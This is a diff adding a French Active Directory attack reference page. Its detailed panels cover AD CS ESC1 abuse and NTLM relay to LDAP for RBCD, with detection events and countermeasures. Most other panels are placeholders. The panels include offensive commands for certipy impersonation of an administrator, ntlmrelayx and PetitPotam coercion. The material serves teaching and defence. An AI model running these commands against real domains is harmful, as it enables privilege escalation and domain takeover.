+      <div class="ad-point">Sur un domaine <strong>à jour</strong>, le KDC s&rsquo;appuie en priorité sur le SID embossé dans le certificat — celui de l&rsquo;attaquant. ESC1 ne passe alors que si la correspondance forte n&rsquo;est pas appliquée (<code>StrongCertificateBindingEnforcement</code>), ou si le compte visé autorise encore <strong>RC4</strong> : le KDC retombe sur l&rsquo;UPN.</div>
+      <div class="ad-point">À défaut, le certificat reste utilisable en <strong>Schannel</strong> : LDAPS, RDP avec certificat, ou authentification IIS.</div>
+      <div class="ad-point">C&rsquo;est le même schéma pour <strong>ESC2</strong> (EKU trop large) et <strong>ESC3</strong> (agent d&rsquo;inscription) ; seul le levier change.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Audit des modèles : <code>certipy find -vulnerable</code>, ou Locksmith côté Windows. Un seul modèle fautif suffit.</div>
+      <div class="ad-point"><strong>4886 / 4887</strong> sur la CA : demandes et émissions de certificats par un modèle donné, à comparer avec les usages attendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer <code>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT</code>, exiger une approbation, resserrer les droits d&rsquo;inscription, et appliquer <code>StrongCertificateBindingEnforcement</code>.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy find -dc-ip 10.0.0.10 -u user -p mdp -vulnerable</code>.</div>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleVulnerable -upn administrateur -dc-ip 10.0.0.10</code> puis <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc2-esc3" aria-labelledby="ad-t-esc2-esc3" data-panneau="esc2-esc3">
+      <h2>ESC2 &amp; ESC3</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc4" aria-labelledby="ad-t-esc4" data-panneau="esc4">
+      <h2>ESC4</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc6" aria-labelledby="ad-t-esc6" data-panneau="esc6">
+      <h2>ESC6</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc15" aria-labelledby="ad-t-esc15" data-panneau="esc15">
+      <h2>ESC15</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc8" aria-labelledby="ad-t-esc8" data-panneau="esc8">
+      <h2>ESC8</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc11" aria-labelledby="ad-t-esc11" data-panneau="esc11">
+      <h2>ESC11</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc9" aria-labelledby="ad-t-esc9" data-panneau="esc9">
+      <h2>ESC9</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc10" aria-labelledby="ad-t-esc10" data-panneau="esc10">
+      <h2>ESC10</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc16" aria-labelledby="ad-t-esc16" data-panneau="esc16">
+      <h2>ESC16</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-certifried" aria-labelledby="ad-t-certifried" data-panneau="certifried">
+      <h2>Certifried</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-shadow-credentials" aria-labelledby="ad-t-shadow-credentials" data-panneau="shadow-credentials">
+      <h2>Shadow Credentials</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc17" aria-labelledby="ad-t-esc17" data-panneau="esc17">
+      <h2>ESC17</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-petitpotam" aria-labelledby="ad-t-petitpotam" data-panneau="petitpotam">
+      <h2>PetitPotam</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-printerbug" aria-labelledby="ad-t-printerbug" data-panneau="printerbug">
+      <h2>PrinterBug</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dfscoerce-shadowcoerce" aria-labelledby="ad-t-dfscoerce-shadowcoerce" data-panneau="dfscoerce-shadowcoerce">
+      <h2>DFSCoerce &amp; ShadowCoerce</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-privexchange" aria-labelledby="ad-t-privexchange" data-panneau="privexchange">
+      <h2>PrivExchange</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-ldap-rbcd" aria-labelledby="ad-t-relais-ldap-rbcd" data-panneau="relais-ldap-rbcd">
+      <h2>Relais NTLM vers LDAP</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Pas besoin de casser un hash : on le fait passer ailleurs. On force une machine à s&rsquo;authentifier chez nous, et on relaie sa négociation NTLM telle quelle vers le LDAP du contrôleur de domaine. La session qui s&rsquo;ouvre est la sienne — et une machine a le droit d&rsquo;écrire son propre objet.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/relais-ldap-rbcd.html" title="Relais NTLM vers LDAP — jusqu&#39;au RBCD" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/relais-ldap-rbcd.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">NTLM est un échange en trois messages. Rien n&rsquo;oblige les trois à passer par la même machine : celui qui se trouve au milieu peut transmettre NEGOTIATE et AUTHENTICATE au serveur de son choix. Le contrôleur de domaine croit parler à SRV02 — et il parle bien à SRV02, par l&rsquo;intermédiaire de l&rsquo;attaquant.</div>
+      <div class="ad-point"><strong>Prérequis 1</strong> : forcer une machine à s&rsquo;authentifier (PetitPotam, PrinterBug, DFSCoerce…) sur un hôte de l&rsquo;attaquant.</div>
+      <div class="ad-point"><strong>Prérequis 2</strong> : LDAP <strong>sans signature obligatoire</strong> ni liaison de canal (<code>LDAP channel binding</code> non exigé). C&rsquo;est le défaut avant les mises à jour de 2020-2022 ; Windows Server 2025 impose la signature d&rsquo;office.</div>
+      <div class="ad-point"><strong>Butin</strong> : une session LDAP au nom d&rsquo;un compte machine. Un compte machine peut écrire <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> sur <strong>son propre</strong> objet : d&rsquo;où l&rsquo;écriture du RBCD.</div>
+      <h3>Pourquoi pas le mot de passe</h3>
+      <div class="ad-texte">Le relais ne casse rien. La réponse NTLMv2 contient un hash du CHALLENGE scellé avec la clé du compte : impossible à inverser, mais parfaitement réjouable auprès du bon serveur. C&rsquo;est toute la différence avec un empoisonnement LLMNR/NBT-NS simple, où l&rsquo;on ne récolte qu&rsquo;un hash à casser.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4776</strong> (validation d&rsquo;identifiants NTLM) sur le DC, pour un compte machine, en provenance d&rsquo;un hôte qui n&rsquo;est pas cette machine.</div>
+      <div class="ad-point">Négociations NTLM vers LDAP sans signature (<code>LDAP</code> en clair, port 389) depuis un poste de travail ordinaire.</div>
+      <div class="ad-point"><strong>Parade</strong> : exiger la signature LDAP et la liaison de canal LDAP, activer la signature SMB, ETFD (Extended Protection for Authentication) sur les services HTTP, et couper la coercition (arrêter le spooler sur les DC).</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --delegate-access --no-dump</code>.</div>
+      <div class="ad-point">Côté coercition : <code>PetitPotam.py -d domaine.lab -u user -p mdp attacker.domaine.lab dc.domaine.lab</code>, ou <code>printerbug.py</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-webdav-webclient" aria-labelledby="ad-t-webdav-webclient" data-panneau="webdav-webclient">
+      <h2>WebDAV &amp; WebClient</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-cve-2025-33073" aria-labelledby="ad-t-cve-2025-33073" data-panneau="cve-2025-33073">
+      <h2>CVE-2025-33073</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-drop-the-mic" aria-labelledby="ad-t-drop-the-mic" data-panneau="drop-the-mic">
+      <h2>Drop the MIC</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-exchange" aria-labelledby="ad-t-relais-exchange" data-panneau="relais-exchange">
+      <h2>Relais NTLM vers Exchange</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-empoisonnement-llmnr" aria-labelledby="ad-t-empoisonnement-llmnr" data-panneau="empoisonnement-llmnr">
+      <h2>LLMNR, NBT-NS &amp; mDNS</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-mitm6" aria-labelledby="ad-t-mitm6" data-panneau="mitm6">
+      <h2>mitm6</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adidns" aria-labelledby="ad-t-adidns" data-panneau="adidns">
+      <h2>ADIDNS</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-wpad" aria-labelledby="ad-t-wpad" data-panneau="wpad">
+      <h2>WPAD</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dcsync" aria-labelledby="ad-t-dcsync" data-panneau="dcsync">
+      <h2>DCSync</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-ntdsdit" aria-labelledby="ad-t-ntdsdit" data-panneau="ntdsdit">
+      <h2>Extraction de ntds.dit</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gpp-cpassword" aria-labelledby="ad-t-gpp-cpassword" data-panneau="gpp-cpassword">
+      <h2>GPP cpassword</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-laps" aria-labelledby="ad-t-laps" data-panneau="laps">
+      <h2>LAPS</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gmsa" aria-labelledby="ad-t-gmsa" data-panneau="gmsa">
+      <h2>gMSA</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-lsass" aria-labelledby="ad-t-lsass" data-panneau="lsass">
+      <h2>Dump de LSASS</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-token-impersonation" aria-labelledby="ad-t-token-impersonation" data-panneau="token-impersonation">
+      <h2>Impersonation de token</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-ticket-export" aria-labelledby="ad-t-ticket-export" data-panneau="ticket-export">
+      <h2>Export de tickets Kerberos</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-password-spraying" aria-labelledby="ad-t-password-spraying" data-panneau="password-spraying">
+      <h2>Password spraying</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-groupe" aria-labelledby="ad-t-genericall-groupe" data-panneau="genericall-groupe">
+      <h2>GenericAll sur un groupe</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-droits-ordinateur" aria-labelledby="ad-t-droits-ordinateur" data-panneau="droits-ordinateur">
+      <h2>Droits d&#39;écriture sur un ordinateur</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-writeowner-writedacl" aria-labelledby="ad-t-writeowner-writedacl" data-panneau="writeowner-writedacl">
+      <h2>WriteOwner puis WriteDACL</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-utilisateur" aria-labelledby="ad-t-genericall-utilisateur" data-panneau="genericall-utilisateur">
+      <h2>GenericAll sur un utilisateur</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-exchange-windows-permissions" aria-labelledby="ad-t-exchange-windows-permissions" data-panneau="exchange-windows-permissions">
+      <h2>Exchange Windows Permissions</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-badsuccessor" aria-labelledby="ad-t-badsuccessor" data-panneau="badsuccessor">
+      <h2>BadSuccessor</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gpo-abuse" aria-labelledby="ad-t-gpo-abuse" data-panneau="gpo-abuse">
+      <h2>GPO détournée</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-extrasid" aria-labelledby="ad-t-extrasid" data-panneau="extrasid">
+      <h2>ExtraSID (enfant vers parent)</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-trust-ticket" aria-labelledby="ad-t-trust-ticket" data-panneau="trust-ticket">
+      <h2>Trust Ticket</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-proxylogon" aria-labelledby="ad-t-proxylogon" data-panneau="proxylogon">
+      <h2>ProxyLogon</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-proxyshell" aria-labelledby="ad-t-proxyshell" data-panneau="proxyshell">
+      <h2>ProxyShell</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-pxe" aria-labelledby="ad-t-sccm-pxe" data-panneau="sccm-pxe">
+      <h2>PXE — secrets dans les images</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-client-push" aria-labelledby="ad-t-sccm-client-push" data-panneau="sccm-client-push">
+      <h2>Client push install</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-naa" aria-labelledby="ad-t-sccm-naa" data-panneau="sccm-naa">
+      <h2>NAA et secrets de stratégie</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sauvegardes-ntds" aria-labelledby="ad-t-sauvegardes-ntds" data-panneau="sauvegardes-ntds">
+      <h2>Restaurer la base AD</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-mssql-liens" aria-labelledby="ad-t-mssql-liens" data-panneau="mssql-liens">
+      <h2>MSSQL — liens de confiance</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-wsus" aria-labelledby="ad-t-wsus" data-panneau="wsus">
+      <h2>WSUS</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-hash" aria-labelledby="ad-t-pass-the-hash" data-panneau="pass-the-hash">
+      <h2>Pass-the-Hash</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-ticket" aria-labelledby="ad-t-pass-the-ticket" data-panneau="pass-the-ticket">
+      <h2>Pass-the-Ticket</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-certificate" aria-labelledby="ad-t-pass-the-certificate" data-panneau="pass-the-certificate">
+      <h2>Pass-the-Certificate</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-execution-distante" aria-labelledby="ad-t-execution-distante" data-panneau="execution-distante">
+      <h2>Exécution distante</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-potato" aria-labelledby="ad-t-potato" data-panneau="potato">
+      <h2>Potato</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-privileges" aria-labelledby="ad-t-privileges" data-panneau="privileges">
+      <h2>Privilèges abusables</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-integres" aria-labelledby="ad-t-groupes-integres" data-panneau="groupes-integres">
+      <h2>Groupes intégrés</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-printnightmare" aria-labelledby="ad-t-printnightmare" data-panneau="printnightmare">
+      <h2>PrintNightmare</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-uac-bypass" aria-labelledby="ad-t-uac-bypass" data-panneau="uac-bypass">
+      <h2>Contournement d&#39;UAC</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-skeleton-key" aria-labelledby="ad-t-skeleton-key" data-panneau="skeleton-key">
+      <h2>Skeleton Key</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dcshadow" aria-labelledby="ad-t-dcshadow" data-panneau="dcshadow">
+      <h2>DCShadow</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adminsdholder" aria-labelledby="ad-t-adminsdholder" data-panneau="adminsdholder">
+      <h2>AdminSDHolder</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sid-history" aria-labelledby="ad-t-sid-history" data-panneau="sid-history">
+      <h2>SID History</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-krbtgt-double-reset" aria-labelledby="ad-t-krbtgt-double-reset" data-panneau="krbtgt-double-reset">
+      <h2>krbtgt : réinitialiser deux fois</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adsync" aria-labelledby="ad-t-adsync" data-panneau="adsync">
+      <h2>Compte de synchronisation</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-syncvalence" aria-labelledby="ad-t-syncvalence" data-panneau="syncvalence">
+      <h2>Syncvalence</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-seamless-sso" aria-labelledby="ad-t-seamless-sso" data-panneau="seamless-sso">
+      <h2>Seamless SSO</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-cloud-kerberos-trust" aria-labelledby="ad-t-cloud-kerberos-trust" data-panneau="cloud-kerberos-trust">
+      <h2>Cloud Kerberos trust</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-prt-theft" aria-labelledby="ad-t-prt-theft" data-panneau="prt-theft">
+      <h2>Vol de PRT</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adfs-golden" aria-labelledby="ad-t-adfs-golden" data-panneau="adfs-golden">
+      <h2>Golden Federation</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+  </div>
+</section>
+
+<script>
+  (function () {
+    var root = document.querySelector('[data-ad-tabs]');
+    if (!root) return;
+    root.classList.add('ad-js');
+    var onglets = Array.prototype.slice.call(root.querySelectorAll('.ad-onglet'));
+    var barres = Array.prototype.slice.call(root.querySelectorAll('.ad-barre[data-parent]'));
+    var panneaux = Array.prototype.slice.call(root.querySelectorAll('[data-panneau]'));
+    var feuilles = onglets.filter(function (o) { return o.hasAttribute('data-panneau'); });
+
+    function ajuster(cadre) {
+      try {
+        var racine = cadre.contentDocument && cadre.contentDocument.querySelector('[data-motion-root]');
+        if (!racine) return;
+        var haut = Math.ceil(racine.getBoundingClientRect().height) + 96;
+        if (Math.abs(cadre.clientHeight - haut) > 2) cadre.style.height = haut + 'px';
+      } catch (e) {   }
+    }
+
+    function lancer(cadre) {
+      try {
+        var doc = cadre.contentDocument;
+        var bouton = doc && doc.querySelector('[data-motion-action="play"]');
+        if (bouton && !bouton.disabled) bouton.click();
+      } catch (e) {   }
+    }
+
+    if ('IntersectionObserver' in window) {
+      var observateur = new IntersectionObserver(function (entrees) {
+        entrees.forEach(function (entree) {
+          if (!entree.isIntersecting) return;
+          observateur.unobserve(entree.target);
+          var cadre = entree.target.querySelector('iframe[data-src]');
+          if (cadre && cadre.getAttribute('src')) lancer(cadre);
+        });
+      }, { threshold: 0.4 });
+      panneaux.forEach(function (p) { if (p.querySelector('iframe[data-src]')) observateur.observe(p); });
+    }
+
+    panneaux.forEach(function (p) {
+      var cadre = p.querySelector('iframe[data-src]');
+      if (!cadre) return;
+      cadre.addEventListener('load', function () {
+        setTimeout(function () { if (observateurVisible(p)) lancer(cadre); }, 600);
+        ajuster(cadre);
+        [300, 1000, 2500].forEach(function (delai) { setTimeout(function () { ajuster(cadre); }, delai); });
+      });
+    });
+
+    function observateurVisible(p) {
+      return p.classList.contains('est-actif') && p.getBoundingClientRect().top < window.innerHeight * 0.6;
+    }
+
+    function activer(cible) {
+      if (!feuilles.length) return;
+      var feuille = null, i;
+      for (i = 0; i < feuilles.length; i++) {
+        if (feuilles[i].getAttribute('data-panneau') === cible) { feuille = feuilles[i]; break; }
+      }
+      if (!feuille) {
+        for (i = 0; i < feuilles.length; i++) {
+          if (feuilles[i].getAttribute('data-chemin').indexOf(cible + '/') === 0) { feuille = feuilles[i]; break; }
+        }
+      }
+      feuille = feuille || feuilles[0];
+      var chemin = feuille.getAttribute('data-chemin');
+      var slug = feuille.getAttribute('data-panneau');
+
+      barres.forEach(function (barre) { barre.hidden = chemin.indexOf(barre.getAttribute('data-parent') + '/') !== 0; });
+      onglets.forEach(function (o) {
+        var c = o.getAttribute('data-chemin');
+        var actif = chemin === c || chemin.indexOf(c + '/') === 0;
+        o.setAttribute('aria-selected', actif ? 'true' : 'false');
+        o.setAttribute('tabindex', actif ? '0' : '-1');
+        if (actif && o.parentNode.classList.contains('ad-barre')) {
+          o.parentNode.scrollLeft = o.offsetLeft - o.parentNode.clientWidth / 2 + o.offsetWidth / 2;
+        }
+      });
+      panneaux.forEach(function (p) { p.classList.toggle('est-actif', p.getAttribute('data-panneau') === slug); });
+
+      var panneau = document.getElementById('ad-p-' + slug);
+      var cadre = panneau && panneau.querySelector('iframe[data-src]');
+      if (cadre) {
+        if (!cadre.getAttribute('src')) cadre.setAttribute('src', cadre.getAttribute('data-src'));
+        else ajuster(cadre);
+      }
+    }
+
+    onglets.forEach(function (o) {
+      o.addEventListener('click', function () {
+        var cible = o.getAttribute('data-panneau');
+        if (!cible) cible = o.getAttribute('data-chemin') + '/';
+        if (('#' + cible) === location.hash) activer(cible); else location.hash = cible;
+      });
+      o.addEventListener('keydown', function (e) {
+        if (e.key !== 'ArrowRight' && e.key !== 'ArrowLeft') return;
+        var voisins = Array.prototype.filter.call(o.parentNode.querySelectorAll('.ad-onglet'), function (x) { return x.offsetParent !== null; });
+        var i = voisins.indexOf(o);
+        if (i < 0) return;
+        e.preventDefault();
+        voisins[(i + (e.key === 'ArrowRight' ? 1 : voisins.length - 1)) % voisins.length].click();
+      });
+    });
+
+    window.addEventListener('hashchange', function () { activer(decodeURIComponent(location.hash.slice(1))); });
+    activer(decodeURIComponent(location.hash.slice(1)));
+
+    var delai;
+    window.addEventListener('resize', function () {
+      clearTimeout(delai);
+      delai = setTimeout(function () {
+        panneaux.forEach(function (p) { var c = p.querySelector('iframe[data-src]'); if (c && c.getAttribute('src')) ajuster(c); });
+      }, 150);
+    });
+  })();
+</script>
 
   </article>
 </section>
